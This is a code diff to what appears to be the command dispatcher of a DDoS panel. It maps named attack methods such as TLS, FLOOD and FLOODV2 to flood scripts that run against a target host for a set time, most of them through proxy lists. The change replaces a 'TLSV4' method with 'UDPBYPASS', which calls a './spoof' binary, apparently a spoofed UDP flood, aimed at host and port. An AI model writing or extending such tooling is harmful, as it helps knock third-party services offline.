@@ -14,7 +14,7 @@ const methods = {
   TLS: 'tls.js',
   TLSV2: 'tlsv2.js',
   TLSV3: 'tlsv3.js',
-  TLSV4: 'tlsv4.js',
+  UDPBYPASS: 'spoof',
   FLOODV2: 'm-flood.js',
   HTTPS: 'https.js',
   SCRAPE: 'sc.js',
@@ -34,7 +34,7 @@ const activeProcesses = new Map();
 function generateCommand(method, host, time, port) {
   switch (method) {
     case 'TLS':       return `node tls.js ${host} ${time} 4 proxy.txt 32`;
-    case 'TLSV4':     return `node tlsv4.js ${host} ${time} 50 8`;
+    case 'UDPBYPASS':     return `./spoof ${host} ${port} ${time} 32`;
     case 'FLOOD':     return `node flood.js ${host} ${time} 50 4 proxy.txt`;
     case 'FLOODX':    return `node floodx.js ${host} ${time} 8 3 proxy.txt`;
     case 'FLOODV2':   return `node m-flood.js ${host} ${time} 32 4 proxy.txt --full`;
